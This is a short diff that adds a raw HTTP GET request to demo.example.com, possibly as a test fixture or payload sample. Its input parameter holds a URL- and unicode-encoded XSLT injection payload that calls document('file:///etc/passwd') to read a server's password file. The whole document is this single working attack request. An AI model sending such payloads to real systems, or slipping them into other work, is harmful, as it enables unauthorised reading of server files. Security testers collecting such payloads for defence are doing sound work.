@@ -1,0 +1,4 @@
+GET /a?input=\u003Cxsl:apply-templates%20select%3D\u0022document(\u0027file:///etc/passwd\u0027)\u0022/\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
